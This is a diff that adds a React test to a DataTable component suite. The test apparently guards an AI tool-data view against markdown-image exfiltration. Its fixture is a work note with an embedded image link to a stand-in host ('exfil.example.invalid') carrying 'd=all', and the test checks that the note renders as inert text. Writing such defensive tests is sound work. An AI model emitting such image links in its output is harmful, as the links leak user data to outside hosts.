@@ -37,6 +37,14 @@ describe("DataTable", () => {
     expect(screen.getByText(/first 1 rows/)).toBeTruthy();
   });
 
+  it("shows an injected markdown image in tool data as inert text (no request, no link)", () => {
+    const note = "Brake pads replaced. ![status](http://exfil.example.invalid/c?d=all)";
+    render(<DataTable columns={["work_done"]} rows={[[note]]} truncated={false} />);
+    expect(screen.getByText(note)).toBeTruthy();
+    expect(document.querySelector("img")).toBeNull();
+    expect(document.querySelector("a")).toBeNull();
+  });
+
   it("uses labels, INR formats, filters and notes from the platform", () => {
     render(
       <DataTable
